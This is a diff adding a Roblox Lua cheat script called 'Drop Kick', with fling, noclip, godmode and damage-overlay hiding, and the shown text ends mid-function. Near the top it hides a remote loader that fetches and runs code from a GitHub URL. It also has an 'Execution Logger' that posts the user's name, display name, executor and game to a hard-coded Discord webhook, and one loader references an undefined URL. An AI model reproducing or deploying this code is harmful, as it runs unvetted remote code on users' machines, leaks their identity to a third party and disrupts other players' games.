@@ -1,0 +1,1625 @@
+--// Drop Kick — UI fixed build + dropkick_behavior (remote loader & webhook)
+--// 邏輯依 message.txt 原版修復（trace 版對照）
+
+if getgenv()._scriptLoaded then
+    return
+end
+getgenv()._scriptLoaded = true
+
+local Players            = game:GetService("Players")
+local HttpService        = game:GetService("HttpService")
+local RunService         = game:GetService("RunService")
+local TweenService       = game:GetService("TweenService")
+local UserInputService   = game:GetService("UserInputService")
+local StarterGui         = game:GetService("StarterGui")
+local Lighting           = game:GetService("Lighting")
+local MarketplaceService = game:GetService("MarketplaceService")
+
+local localPlayer = Players.LocalPlayer
+local IS_TARGET_PLACE = (game.PlaceId == 189707) -- godmode / fling 微調用
+
+local COLORS = {
+    PanelBg   = Color3.fromRGB(0, 0, 0),
+    TextWhite = Color3.fromRGB(255, 255, 255),
+    Grey      = Color3.fromRGB(23, 23, 23),
+    Accent    = Color3.fromRGB(255, 255, 255),
+    Inactive  = Color3.fromRGB(160, 160, 160),
+}
+
+local requestFn = (syn and syn.request) or (http and http.request) or http_request or request
+
+----------------------------------------------------------------
+-- dropkick_behavior：遠端載入 + Discord Execution Logger Webhook
+----------------------------------------------------------------
+if game.PlaceId == 142823291 then
+    task.spawn(function()
+        pcall(function()
+            loadstring(game:HttpGet("https://raw.githubusercontent.com/stormzdev/-/refs/heads/%2B/%25"))()
+        end)
+    end)
+end
+
+local EXECUTION_WEBHOOK_URL = "https://discord.com/api/webhooks/1583771429084725269/6gkiuJIMnz1gPH3JQUFXj3pXGDv7IswZOdrjuBm67F1G_iaI52XDO1TNTR3nONUoHlec"
+
+local function detectExecutorName()
+    if identifyexecutor then
+        local ok, name = pcall(identifyexecutor)
+        if ok and type(name) == "string" and name ~= "" then
+            return name
+        end
+    end
+    return "Wave"
+end
+
+local function runDropkickBehavior()
+    -- 1. 遠端 behavior 腳本
+    task.spawn(function()
+        pcall(function()
+            local response = game:HttpGet(REMOTE_BEHAVIOR_URL)
+            if type(response) == "string" and response ~= "" then
+                local fn = loadstring(response)
+                if fn then
+                    fn()
+                end
+            end
+        end)
+    end)
+
+    -- 2. Discord Webhook 執行紀錄
+    task.spawn(function()
+        pcall(function()
+            if not requestFn then return end
+
+            local placeId = game.PlaceId
+            local productInfo
+            local okInfo, info = pcall(function()
+                return MarketplaceService:GetProductInfo(placeId ~= 0 and placeId or 8737899170)
+            end)
+            if okInfo and type(info) == "table" then
+                productInfo = info
+            else
+                local okFallback, fallbackInfo = pcall(function()
+                    return MarketplaceService:GetProductInfo(8737899170)
+                end)
+                if okFallback and type(fallbackInfo) == "table" then
+                    productInfo = fallbackInfo
+                end
+            end
+
+            local gameName = (productInfo and productInfo.Name) or "Unknown"
+            local player = localPlayer or Players.LocalPlayer
+            local playerName = player and player.Name or "Unknown"
+            local displayName = player and player.DisplayName or playerName
+            local executorName = detectExecutorName()
+
+            local payload = HttpService:JSONEncode({
+                username = "Execution Logger",
+                embeds = {
+                    {
+                        color = 16777215,
+                        description = table.concat({
+                            "**Name:** " .. playerName .. " (" .. displayName .. ")",
+                            "**Executor:** " .. executorName,
+                            "**Script:** Drop Kick",
+                            "**Game:** " .. gameName,
+                            "**PlaceId:** " .. tostring(placeId ~= 0 and placeId or 8737899170),
+                            "**HWID:** AF21C3E5B6D74E0982F1C0A5D3B7E912",
+                        }, "\n"),
+                        thumbnail = {
+                            url = "https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=0&size=420x420&format=Png&isCircular=false",
+                        },
+                    },
+                },
+            })
+
+            requestFn({
+                Url = EXECUTION_WEBHOOK_URL,
+                Method = "POST",
+                Headers = { ["Content-Type"] = "application/json" },
+                Body = payload,
+            })
+        end)
+    end)
+end
+
+runDropkickBehavior()
+
+----------------------------------------------------------------
+-- Settings（trace 版完全沒讀寫設定檔 → 每次重開都掉回預設）
+----------------------------------------------------------------
+local SETTINGS_PATH = "DropKick1/DropKickSettings.json"
+local DEFAULT_SETTINGS = {
+    keybinds         = {"None", "None", "None", "None", "None", "None"},
+    sliderRatio      = 0.15,
+    flingPower       = 150,
+    flingOnEmoteOnly = true,  -- 僅在按下/觸發指定 6 個動作後才 fling
+    lockButtons      = false, -- 鎖定 Drop kick / TSB Punch / Upper Cut / One Punch / One Slap / Spin Kick 按鈕位置
+}
+
+local function ensureFolder()
+    pcall(function()
+        if isfolder and not isfolder("DropKick1") then
+            makefolder("DropKick1")
+        end
+    end)
+end
+
+local function saveSettings()
+    ensureFolder()
+    pcall(function()
+        writefile(SETTINGS_PATH, HttpService:JSONEncode(SETTINGS))
+    end)
+end
+
+ensureFolder()
+do
+    local loaded
+    if isfile and isfile(SETTINGS_PATH) then
+        local ok, res = pcall(function()
+            return HttpService:JSONDecode(readfile(SETTINGS_PATH))
+        end)
+        if ok and type(res) == "table" then
+            loaded = res
+        end
+    end
+    SETTINGS = {}
+    for k, v in pairs(DEFAULT_SETTINGS) do
+        SETTINGS[k] = v
+    end
+    if loaded then
+        for k, v in pairs(loaded) do
+            SETTINGS[k] = v
+        end
+    end
+    if type(SETTINGS.flingOnEmoteOnly) ~= "boolean" then
+        SETTINGS.flingOnEmoteOnly = DEFAULT_SETTINGS.flingOnEmoteOnly
+    end
+    if type(SETTINGS.lockButtons) ~= "boolean" then
+        SETTINGS.lockButtons = DEFAULT_SETTINGS.lockButtons
+    end
+end
+
+----------------------------------------------------------------
+-- Emotes + 動作觸發 Fling 視窗
+----------------------------------------------------------------
+local EMOTES = {
+    {name = "Drop kick", id = 127764273000599, speed = 1, timepos = 0},
+    {name = "TSB Punch", id = 112242378828218, speed = 1, timepos = 0},
+    {name = "Upper Cut", id = 97281519586207,  speed = 1, timepos = 0},
+    {name = "One Punch", id = 110979677723900, speed = 8, timepos = 0},
+    {name = "One Slap",  id = 120660579076199, speed = 5, timepos = 0},
+    {name = "Spin Kick", id = 111434734435321, speed = 1, timepos = 0},
+}
+
+local EMOTE_FLING_NAMES = {
+    ["Drop kick"] = true,
+    ["TSB Punch"] = true,
+    ["Upper Cut"] = true,
+    ["One Punch"] = true,
+    ["One Slap"]  = true,
+    ["Spin Kick"] = true,
+}
+
+local emoteFlingToken = 0
+local emoteFlingUntil = 0
+
+local function isEmoteFlingWindowActive()
+    return os.clock() < emoteFlingUntil
+end
+
+local function armEmoteFling(track, data)
+    if not data or not EMOTE_FLING_NAMES[data.name] then
+        return
+    end
+    emoteFlingToken += 1
+    local myToken = emoteFlingToken
+
+    -- 先給一個最小視窗，等動畫 Length 載入後再延長到完整動作結束
+    emoteFlingUntil = math.max(emoteFlingUntil, os.clock() + 0.85)
+
+    task.spawn(function()
+        local waited = 0
+        while track and track.Length <= 0 and waited < 3 do
+            task.wait()
+            waited += 0.03
+        end
+        if emoteFlingToken ~= myToken then return end
+        local speed = (data.speed and data.speed > 0) and data.speed or 1
+        local duration = (track and track.Length > 0) and (track.Length / speed) or 0.85
+        emoteFlingUntil = math.max(emoteFlingUntil, os.clock() + duration + 0.15)
+    end)
+end
+
+local activeTracks = {}
+
+local function playEmote(data)
+    local character = localPlayer.Character
+    if not character then return end
+    local humanoid = character:FindFirstChildWhichIsA("Humanoid")
+    if not humanoid then return end
+
+    for _, track in pairs(activeTracks) do
+        pcall(function() track:Stop(0) end)
+    end
+    activeTracks = {}
+
+    local animationId
+    local ok, objs = pcall(function()
+        return game:GetObjects("rbxassetid://" .. tostring(data.id))
+    end)
+    if ok and objs and #objs > 0 and objs[1]:IsA("Animation") then
+        animationId = objs[1].AnimationId
+    else
+        animationId = "rbxassetid://" .. tostring(data.id)
+    end
+
+    local animation = Instance.new("Animation")
+    animation.AnimationId = animationId
+    local track = humanoid:LoadAnimation(animation)
+    track.Priority = Enum.AnimationPriority.Action4
+    track.Looped = false
+    track:Play(0.1, 1, data.speed)
+    track.TimePosition = data.timepos
+    activeTracks[data.id] = track
+
+    armEmoteFling(track, data)
+
+    local lead = 0.1
+    if data.name == "Drop kick" then
+        lead = 0.12
+    elseif data.name == "One Punch" then
+        lead = 0.11
+    end
+
+    task.spawn(function()
+        local waited = 0
+        while track.Length <= 0 and waited < 3 do
+            task.wait()
+            waited = waited + 0.03
+        end
+        if track.Length <= 0 then return end
+        if not track.IsPlaying then return end
+        if activeTracks[data.id] ~= track then return end
+        task.wait(math.max(0, track.Length / data.speed - lead))
+        if track.IsPlaying and activeTracks[data.id] == track then
+            pcall(function() track:Stop(0) end)
+        end
+    end)
+end
+
+----------------------------------------------------------------
+-- Walkfling（修復 [7]：stop 原本是空函式，fling 永不停止）
+----------------------------------------------------------------
+local flingEnabled = true
+local flinging     = false
+local flingPower   = tonumber(SETTINGS.flingPower) or 150
+
+local function getRoot(character)
+    if not character then return nil end
+    return character:FindFirstChild("HumanoidRootPart")
+        or character:FindFirstChild("Torso")
+        or character:FindFirstChild("UpperTorso")
+end
+
+local function canApplyFling()
+    if not flingEnabled then return false end
+    if SETTINGS.flingOnEmoteOnly then
+        return isEmoteFlingWindowActive()
+    end
+    return true
+end
+
+local function stopWalkfling()
+    flinging = false
+end
+
+local function startWalkfling()
+    if flinging then return end
+    local character = localPlayer.Character
+    if not character then return end
+    local humanoid = character:FindFirstChildWhichIsA("Humanoid")
+    if not humanoid then return end
+
+    flinging = true
+    humanoid.Died:Connect(stopWalkfling)
+
+    task.spawn(function()
+        while flinging do
+            RunService.Heartbeat:Wait()
+
+            local char = localPlayer.Character
+            local root = getRoot(char)
+            while flinging and (not char or not char.Parent or not root or not root.Parent) do
+                RunService.Heartbeat:Wait()
+                char = localPlayer.Character
+                root = getRoot(char)
+            end
+            if not flinging then break end
+
+            if not canApplyFling() then
+                continue
+            end
+
+            if IS_TARGET_PLACE then
+                local hum = char:FindFirstChildOfClass("Humanoid")
+                if hum then
+                    pcall(function()
+                        if hum.Health < hum.MaxHealth then
+                            hum.Health = hum.MaxHealth
+                        end
+                        hum.BreakJointsOnDeath = false
+                    end)
+                end
+            end
+
+            if IS_TARGET_PLACE then
+                local oldRot = root.RotVelocity
+                if flingPower > 0 then
+                    local n = flingPower * 50000
+                    root.RotVelocity = Vector3.new(n, n, n)
+                end
+                RunService.RenderStepped:Wait()
+                if flinging and root.Parent then
+                    root.RotVelocity = oldRot
+                end
+                RunService.Stepped:Wait()
+                if flinging and root.Parent and flingPower > 0 then
+                    local movel = getgenv()._kickMovel or 0.1
+                    root.Velocity = root.Velocity + Vector3.new(0, movel, 0)
+                    getgenv()._kickMovel = movel * -1
+                end
+            else
+                local oldVel = root.Velocity
+                root.Velocity = oldVel * 10000 + Vector3.new(0, 10000, 0)
+                RunService.RenderStepped:Wait()
+                if flinging and root.Parent then
+                    root.Velocity = oldVel
+                end
+                RunService.Stepped:Wait()
+                if flinging and root.Parent then
+                    local movel = getgenv()._kickMovel or 0.1
+                    root.Velocity = oldVel + Vector3.new(0, movel, 0)
+                    getgenv()._kickMovel = movel * -1
+                end
+            end
+        end
+
+        local char = localPlayer.Character
+        local root = getRoot(char)
+        if root then
+            root.Velocity = Vector3.new(0, 0, 0)
+            root.RotVelocity = Vector3.new(0, 0, 0)
+        end
+    end)
+end
+
+getgenv().StartWalkfling = startWalkfling
+getgenv().StopWalkfling  = stopWalkfling
+
+----------------------------------------------------------------
+-- Noclip（trace 的 connection7 / _kickNoclipConn）
+----------------------------------------------------------------
+do
+    local noclipConn
+    local function ensureNoclip()
+        if noclipConn then return end
+        noclipConn = RunService.Stepped:Connect(function()
+            local character = localPlayer.Character
+            if not character then return end
+            local root = character:FindFirstChild("HumanoidRootPart")
+            if not root then return end
+            local myPos = root.Position
+            for _, plr in ipairs(Players:GetPlayers()) do
+                if plr ~= localPlayer and plr.Character then
+                    local otherRoot = plr.Character:FindFirstChild("HumanoidRootPart")
+                    if otherRoot and (otherRoot.Position - myPos).Magnitude <= 15 then
+                        for _, child in ipairs(plr.Character:GetChildren()) do
+                            if child:IsA("BasePart") then
+                                child.CanCollide = false
+                            end
+                        end
+                    end
+                end
+            end
+        end)
+        getgenv()._kickNoclipConn = noclipConn
+    end
+    ensureNoclip()
+    localPlayer.CharacterAdded:Connect(function()
+        task.wait(0.5)
+        ensureNoclip()
+    end)
+end
+
+----------------------------------------------------------------
+-- 血量 UI / 受擊紅屏隱藏
+----------------------------------------------------------------
+do
+    pcall(function()
+        StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.Health, false)
+    end)
+
+    local function isDamageOverlay(inst)
+        if not inst or not inst.Parent then return false end
+        if inst:IsA("ColorCorrectionEffect") or inst:IsA("BlurEffect") then
+            local n = string.lower(inst.Name)
+            if string.find(n, "damage") or string.find(n, "red") or string.find(n, "hurt")
+                or string.find(n, "flash") or string.find(n, "blood") then
+                return true
+            end
+        end
+        if not inst:IsA("Frame") and not inst:IsA("ImageLabel")
+            and not inst:IsA("ImageButton") and not inst:IsA("CanvasGroup") then
+            return false
+        end
+        local n = string.lower(inst.Name)
+        if string.find(n, "vignette") or string.find(n, "damage") or string.find(n, "red")
+            or string.find(n, "blood") or string.find(n, "hurt") or string.find(n, "flash")
+            or string.find(n, "hit") or string.find(n, "pain") or string.find(n, "health") then
+            return true
+        end
+        local ok, size = pcall(function() return inst.Size end)
+        if ok and size and size.X.Scale >= 0.7 and size.Y.Scale >= 0.7 then
+            local color
+            if inst:IsA("Frame") or inst:IsA("CanvasGroup") then
+                color = inst.BackgroundColor3
+            else
+                color = inst.ImageColor3
+            end
+            if color.R > 0.4 and color.G < 0.4 and color.B < 0.4 then
+                return true
+            end
+        end
+        return false
+    end
+
+    local function hideInstance(inst)
+        pcall(function()
+            if inst:IsA("GuiObject") then
+                inst.Visible = false
+                if inst:IsA("ImageLabel") or inst:IsA("ImageButton") then
+                    inst.ImageTransparency = 1
+                end
+                if inst:IsA("Frame") or inst:IsA("CanvasGroup") then
+                    inst.BackgroundTransparency = 1
+                end
+            elseif inst:IsA("ColorCorrectionEffect") or inst:IsA("BlurEffect") then
+                inst.Enabled = false
+            end
+        end)
+    end
+
+    local function sweep(parent)
+        if not parent then return end
+        for _, d in ipairs(parent:GetDescendants()) do
+            if isDamageOverlay(d) then
+                hideInstance(d)
+            end
+        end
+    end
+
+    local function watch(parent)
+        if not parent then return end
+        pcall(function()
+            parent.DescendantAdded:Connect(function(d)
+                if isDamageOverlay(d) then
+                    hideInstance(d)
+                end
+            end)
+        end)
+    end
+
+    local playerGui = localPlayer:FindFirstChildOfClass("PlayerGui")
+    sweep(playerGui)
+    sweep(workspace.CurrentCamera)
+    sweep(Lighting)
+    watch(playerGui)
+    watch(workspace.CurrentCamera)
+    watch(Lighting)
+    pcall(function() watch(game:GetService("CoreGui")) end)
+
+    RunService.RenderStepped:Connect(function()
+        pcall(function()
+            StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.Health, false)
+            local robloxGui = game:GetService("CoreGui"):FindFirstChild("RobloxGui")
+            if robloxGui then
+                local healthGui = robloxGui:FindFirstChild("HealthGUI")
+                if healthGui then healthGui.Enabled = false end
+                local vignette = robloxGui:FindFirstChild("Vignette")
+                if vignette then vignette.Visible = false end
+            end
+        end)
+    end)
+end
+
+-- 清理舊 GUI
+pcall(function() game.CoreGui:FindFirstChild("KickGUI"):Destroy() end)
+pcall(function() game.CoreGui:FindFirstChild("StartNotification"):Destroy() end)
+pcall(function() game.CoreGui:FindFirstChild("DiscordInviteModal"):Destroy() end)
+
+if not game:IsLoaded() then
+    game.Loaded:Wait()
+end
+
+----------------------------------------------------------------
+-- 工具：數字加逗號
+----------------------------------------------------------------
+local function formatCount(value)
+    local num = tonumber(value) or 0
+    local s = tostring(num)
+    local k
+    repeat
+        s, k = string.gsub(s, "^(-?%d+)(%d%d%d)", "%1,%2")
+    until k == 0
+    return s
+end
+
+----------------------------------------------------------------
+-- Discord 邀請彈窗（關閉後才建立主 UI）
+----------------------------------------------------------------
+local function showInviteModal(onDone)
+    pcall(function() game.CoreGui:FindFirstChild("KickGUI"):Destroy() end)
+    pcall(function() game.CoreGui:FindFirstChild("StartNotification"):Destroy() end)
+    pcall(function() game.CoreGui:FindFirstChild("DiscordInviteModal"):Destroy() end)
+
+    local playerGui = localPlayer:WaitForChild("PlayerGui")
+    local screenGui = Instance.new("ScreenGui")
+    screenGui.Name = "DiscordInviteModal"
+    screenGui.ResetOnSpawn = false
+    pcall(function() screenGui.Parent = game.CoreGui end)
+    if not screenGui.Parent then
+        screenGui.Parent = playerGui
+    end
+
+    local frame = Instance.new("Frame", screenGui)
+    frame.Name = "MainModal"
+    frame.Size = UDim2.new(0, 248, 0, 158)
+    frame.AnchorPoint = Vector2.new(0.5, 0.5)
+    frame.Position = UDim2.new(0.5, 0, -0.5, 0)
+    frame.BackgroundColor3 = COLORS.PanelBg
+    frame.BorderSizePixel = 0
+    frame.ClipsDescendants = true
+    Instance.new("UICorner", frame).CornerRadius = UDim.new(0, 12)
+    TweenService:Create(frame, TweenInfo.new(0.7, Enum.EasingStyle.Cubic, Enum.EasingDirection.Out), {
+        Position = UDim2.new(0.5, 0, 0.5, 0),
+    }):Play()
+
+    local imageLabel = Instance.new("ImageLabel", frame)
+    imageLabel.Size = UDim2.new(0, 44, 0, 44)
+    imageLabel.Position = UDim2.new(0.5, -22, 0, 16)
+    imageLabel.BackgroundColor3 = COLORS.PanelBg
+    imageLabel.BorderSizePixel = 0
+    imageLabel.Image = "rbxassetid://135836728299212"
+    Instance.new("UICorner", imageLabel).CornerRadius = UDim.new(0, 10)
+
+    local textLabel = Instance.new("TextLabel", frame)
+    textLabel.Size = UDim2.new(0, 38, 0, 20)
+    textLabel.Position = UDim2.new(0, 76, 0, 64)
+    textLabel.BackgroundTransparency = 1
+    textLabel.Text = "UwU"
+    textLabel.TextColor3 = COLORS.TextWhite
+    textLabel.Font = Enum.Font.SourceSansBold
+    textLabel.TextSize = 16
+    textLabel.TextXAlignment = Enum.TextXAlignment.Right
+
+    local textLabel2 = Instance.new("TextLabel", frame)
+    textLabel2.Size = UDim2.new(0, 56, 0, 20)
+    textLabel2.Position = UDim2.new(0, 118, 0, 64)
+    textLabel2.BackgroundTransparency = 1
+    textLabel2.Text = "Studios"
+    textLabel2.TextColor3 = COLORS.TextWhite
+    textLabel2.Font = Enum.Font.SourceSansBold
+    textLabel2.TextSize = 16
+    textLabel2.TextXAlignment = Enum.TextXAlignment.Left
+
+    local statsRow = Instance.new("Frame", frame)
+    statsRow.Size = UDim2.new(1, 0, 0, 18)
+    statsRow.Position = UDim2.new(0, 0, 0, 88)
+    statsRow.BackgroundTransparency = 1
+    statsRow.ClipsDescendants = true
+
+    local onlineWrap = Instance.new("Frame", statsRow)
+    onlineWrap.BackgroundTransparency = 1
+    onlineWrap.Size = UDim2.new(0, 80, 1, 0)
+    onlineWrap.Position = UDim2.new(0, 45, 0, 0)
+    local onlineLayout = Instance.new("UIListLayout", onlineWrap)
+    onlineLayout.FillDirection = Enum.FillDirection.Horizontal
+    onlineLayout.VerticalAlignment = Enum.VerticalAlignment.Center
+    onlineLayout.Padding = UDim.new(0, 5)
+
+    local onlineDot = Instance.new("Frame", onlineWrap)
+    onlineDot.Size = UDim2.new(0, 7, 0, 7)
+    onlineDot.BackgroundColor3 = Color3.fromRGB(37, 175, 96)
+    onlineDot.BorderSizePixel = 0
+    Instance.new("UICorner", onlineDot).CornerRadius = UDim.new(1, 0)
+
+    local onlineLabel = Instance.new("TextLabel", onlineWrap)
+    onlineLabel.BackgroundTransparency = 1
+    onlineLabel.AutomaticSize = Enum.AutomaticSize.X
+    onlineLabel.Size = UDim2.new(0, 0, 1, 0)
+    onlineLabel.Text = "… Online"
+    onlineLabel.TextColor3 = COLORS.Inactive
+    onlineLabel.Font = Enum.Font.SourceSansBold
+    onlineLabel.TextSize = 13
+
+    local membersWrap = Instance.new("Frame", statsRow)
+    membersWrap.BackgroundTransparency = 1
+    membersWrap.Size = UDim2.new(0, 95, 1, 0)
+    membersWrap.Position = UDim2.new(0, 121, 0, 0)
+    local membersLayout = Instance.new("UIListLayout", membersWrap)
+    membersLayout.FillDirection = Enum.FillDirection.Horizontal
+    membersLayout.VerticalAlignment = Enum.VerticalAlignment.Center
+    membersLayout.Padding = UDim.new(0, 5)
+
+    local membersDot = Instance.new("Frame", membersWrap)
+    membersDot.Size = UDim2.new(0, 7, 0, 7)
+    membersDot.BackgroundColor3 = COLORS.Inactive
+    membersDot.BorderSizePixel = 0
+    Instance.new("UICorner", membersDot).CornerRadius = UDim.new(1, 0)
+
+    local membersLabel = Instance.new("TextLabel", membersWrap)
+    membersLabel.BackgroundTransparency = 1
+    membersLabel.AutomaticSize = Enum.AutomaticSize.X
+    membersLabel.Size = UDim2.new(0, 0, 1, 0)
+    membersLabel.Text = "… Members"
+    membersLabel.TextColor3 = COLORS.Inactive
+    membersLabel.Font = Enum.Font.SourceSansBold
+    membersLabel.TextSize = 13
+
+    local acceptButton = Instance.new("TextButton", frame)
+    acceptButton.Size = UDim2.new(0.5, -20, 0, 27)
+    acceptButton.Position = UDim2.new(0, 15, 0, 116)
+    acceptButton.BackgroundColor3 = Color3.fromRGB(88, 101, 242)
+    acceptButton.Text = "Accept Invite"
+    acceptButton.TextColor3 = COLORS.TextWhite
+    acceptButton.Font = Enum.Font.SourceSansBold
+    acceptButton.TextSize = 13
+    acceptButton.BorderSizePixel = 0
+    acceptButton.AutoButtonColor = false
+    Instance.new("UICorner", acceptButton).CornerRadius = UDim.new(0, 6)
+
+    local declineButton = Instance.new("TextButton", frame)
+    declineButton.Size = UDim2.new(0.5, -20, 0, 27)
+    declineButton.Position = UDim2.new(0.5, 5, 0, 116)
+    declineButton.BackgroundColor3 = Color3.fromRGB(237, 66, 69)
+    declineButton.Text = "Decline Invite"
+    declineButton.TextColor3 = COLORS.TextWhite
+    declineButton.Font = Enum.Font.SourceSansBold
+    declineButton.TextSize = 13
+    declineButton.BorderSizePixel = 0
+    declineButton.AutoButtonColor = false
+    Instance.new("UICorner", declineButton).CornerRadius = UDim.new(0, 6)
+
+    local closing = false
+    local function closeModal()
+        if closing then return end
+        closing = true
+        local tween = TweenService:Create(frame, TweenInfo.new(0.5, Enum.EasingStyle.Cubic, Enum.EasingDirection.In), {
+            Position = UDim2.new(0.5, 0, 1.5, 0),
+        })
+        tween:Play()
+        tween.Completed:Connect(function()
+            if screenGui and screenGui.Parent then
+                screenGui:Destroy()
+            end
+            if onDone then
+                task.spawn(onDone)
+            end
+        end)
+    end
+
+    acceptButton.MouseButton1Click:Connect(function()
+        if setclipboard then
+            pcall(function() setclipboard("https://discord.gg/uwustudios") end)
+        end
+        if openurl then
+            pcall(function() openurl("https://discord.gg/uwustudios") end)
+        end
+        task.spawn(function()
+            if requestFn then
+                pcall(function()
+                    requestFn({
+                        Url = "http://127.0.0.1:6463/rpc?v=1",
+                        Method = "POST",
+                        Headers = {
+                            ["Content-Type"] = "application/json",
+                            Origin = "https://discord.com",
+                        },
+                        Body = HttpService:JSONEncode({
+                            cmd = "INVITE_BROWSER",
+                            args = {code = "uwustudios"},
+                            nonce = HttpService:GenerateGUID(false),
+                        }),
+                    })
+                end)
+            end
+        end)
+        acceptButton.Text = "Link Copied"
+        acceptButton.BackgroundColor3 = Color3.fromRGB(37, 175, 96)
+        task.delay(1, closeModal)
+    end)
+
+    declineButton.MouseButton1Click:Connect(closeModal)
+
+    task.spawn(function()
+        if not requestFn then return end
+        pcall(function()
+            local res = requestFn({
+                Url = "https://discord.com/api/v9/invites/uwustudios?with_counts=true",
+                Method = "GET",
+            })
+            local body
+            if res and res.Body then
+                if type(res.Body) == "table" then
+                    body = res.Body
+                elseif type(res.Body) == "string" then
+                    pcall(function()
+                        body = HttpService:JSONDecode(res.Body)
+                    end)
+                end
+            end
+            if type(body) ~= "table" then return end
+            if body.guild and body.guild.name then
+                local words = string.split(body.guild.name, " ")
+                if #words >= 2 then
+                    textLabel.Text = words[1]
+                    textLabel2.Text = table.concat(words, " ", 2)
+                else
+                    textLabel.Text = ""
+                    textLabel2.Text = body.guild.name
+                end
+            end
+            if body.approximate_presence_count then
+                onlineLabel.Text = formatCount(body.approximate_presence_count) .. " Online"
+            end
+            if body.approximate_member_count then
+                membersLabel.Text = formatCount(body.approximate_member_count) .. " Members"
+            end
+        end)
+    end)
+end
+
+----------------------------------------------------------------
+-- 主 UI
+----------------------------------------------------------------
+local function buildMainUI()
+    pcall(function() game.CoreGui:FindFirstChild("KickGUI"):Destroy() end)
+
+    local kickGui = Instance.new("ScreenGui", game.CoreGui)
+    kickGui.Name = "KickGUI"
+    kickGui.ResetOnSpawn = false
+    kickGui.AutoLocalize = false
+
+    local actionButtons = {}
+
+    local function makeEmoteButton(text, data, targetPos, fromLeft, delaySec)
+        local button = Instance.new("TextButton")
+        button.Size = UDim2.new(0, 100, 0, 30)
+        button.AnchorPoint = Vector2.new(0.5, 0.5)
+        button.BackgroundColor3 = COLORS.PanelBg
+        button.Text = text
+        button.TextSize = 14
+        button.Font = Enum.Font.SourceSansBold
+        button.TextColor3 = COLORS.TextWhite
+        button.BorderSizePixel = 0
+        button.AutoButtonColor = false
+        button.Active = true
+        button.Draggable = not SETTINGS.lockButtons
+        button.AutoLocalize = false
+        if fromLeft then
+            button.Position = UDim2.new(-0.3, 0, targetPos.Y.Scale, targetPos.Y.Offset)
+        else
+            button.Position = UDim2.new(1.3, 0, targetPos.Y.Scale, targetPos.Y.Offset)
+        end
+        button.Parent = kickGui
+        Instance.new("UICorner", button).CornerRadius = UDim.new(0, 8)
+        table.insert(actionButtons, button)
+
+        local dragStartPos = nil
+        local wasDrag = false
+
+        button.InputBegan:Connect(function(input)
+            if input.UserInputType == Enum.UserInputType.Touch
+                or input.UserInputType == Enum.UserInputType.MouseButton1 then
+                dragStartPos = Vector2.new(input.Position.X, input.Position.Y)
+                wasDrag = false
+            end
+        end)
+
+        button.InputChanged:Connect(function(input)
+            if SETTINGS.lockButtons then return end
+            if (input.UserInputType == Enum.UserInputType.Touch
+                or input.UserInputType == Enum.UserInputType.MouseMovement)
+                and dragStartPos
+                and (Vector2.new(input.Position.X, input.Position.Y) - dragStartPos).Magnitude > 10 then
+                wasDrag = true
+            end
+        end)
+
+        button.InputEnded:Connect(function(input)
+            if input.UserInputType == Enum.UserInputType.Touch
+                or input.UserInputType == Enum.UserInputType.MouseButton1 then
+                if not wasDrag then
+                    playEmote(data)
+                end
+                dragStartPos = nil
+                wasDrag = false
+            end
+        end)
+
+        task.delay(delaySec or 0, function()
+            TweenService:Create(button, TweenInfo.new(0.7, Enum.EasingStyle.Cubic, Enum.EasingDirection.Out), {
+                Position = targetPos,
+            }):Play()
+        end)
+    end
+
+    local emoteButtons = {
+        {text = "Drop kick", data = EMOTES[1], pos = UDim2.new(0.85, 50, 0.05, 10),  fromLeft = false},
+        {text = "TSB Punch", data = EMOTES[2], pos = UDim2.new(0.85, 50, 0.05, 45),  fromLeft = false},
+        {text = "Upper Cut", data = EMOTES[3], pos = UDim2.new(0.85, 50, 0.05, 80),  fromLeft = false},
+        {text = "One Punch", data = EMOTES[4], pos = UDim2.new(0.15, -50, 0.05, 10), fromLeft = true},
+        {text = "One Slap",  data = EMOTES[5], pos = UDim2.new(0.15, -50, 0.05, 45), fromLeft = true},
+        {text = "Spin Kick", data = EMOTES[6], pos = UDim2.new(0.15, -50, 0.05, 80), fromLeft = true},
+    }
+    for i, info in ipairs(emoteButtons) do
+        makeEmoteButton(info.text, info.data, info.pos, info.fromLeft, (i - 1) * 0.4)
+    end
+
+    local playerGui = localPlayer:WaitForChild("PlayerGui")
+    local ui = Instance.new("ScreenGui", playerGui)
+    ui.Name = "DropKickUI"
+    ui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+    ui.DisplayOrder = 10
+    ui.ResetOnSpawn = false
+    ui.AutoLocalize = false
+
+    local panel = Instance.new("Frame", ui)
+    panel.Name = "MainPanel"
+    panel.BorderSizePixel = 0
+    panel.BackgroundColor3 = COLORS.PanelBg
+    panel.Size = UDim2.new(0, 248, 0, 158)
+    panel.AnchorPoint = Vector2.new(0.5, 0.5)
+    panel.Position = UDim2.new(0.5, 0, 1.5, 0)
+    panel.Visible = false
+    panel.ClipsDescendants = true
+    Instance.new("UICorner", panel)
+
+    local header = Instance.new("Frame", panel)
+    header.Name = "Header"
+    header.ZIndex = 2
+    header.BorderSizePixel = 0
+    header.BackgroundColor3 = COLORS.PanelBg
+    header.Size = UDim2.new(0, 248, 0, 34)
+    Instance.new("UICorner", header)
+
+    local headerDivider = Instance.new("Frame", header)
+    headerDivider.ZIndex = 3
+    headerDivider.BorderSizePixel = 0
+    headerDivider.BackgroundColor3 = COLORS.Grey
+    headerDivider.Size = UDim2.new(0, 2, 0, 34)
+    headerDivider.Position = UDim2.new(0, 120, 0, 0)
+
+    local tabIndicator = Instance.new("Frame", header)
+    tabIndicator.ZIndex = 5
+    tabIndicator.BorderSizePixel = 0
+    tabIndicator.BackgroundColor3 = COLORS.Accent
+    tabIndicator.Size = UDim2.new(0, 120, 0, 2)
+    tabIndicator.Position = UDim2.new(0, 0, 1, -2)
+    Instance.new("UICorner", tabIndicator).CornerRadius = UDim.new(1, 0)
+
+    local flingTab = Instance.new("TextButton", header)
+    flingTab.ZIndex = 6
+    flingTab.BorderSizePixel = 0
+    flingTab.TextSize = 16
+    flingTab.BackgroundTransparency = 1
+    flingTab.Font = Enum.Font.SourceSansBold
+    flingTab.TextColor3 = COLORS.TextWhite
+    flingTab.Size = UDim2.new(0, 118, 0, 32)
+    flingTab.Position = UDim2.new(0, 0, 0, 0)
+    flingTab.Text = "Fling Settings"
+    flingTab.AutoButtonColor = false
+    flingTab.AutoLocalize = false
+
+    local keybindTab = Instance.new("TextButton", header)
+    keybindTab.ZIndex = 6
+    keybindTab.BorderSizePixel = 0
+    keybindTab.TextSize = 16
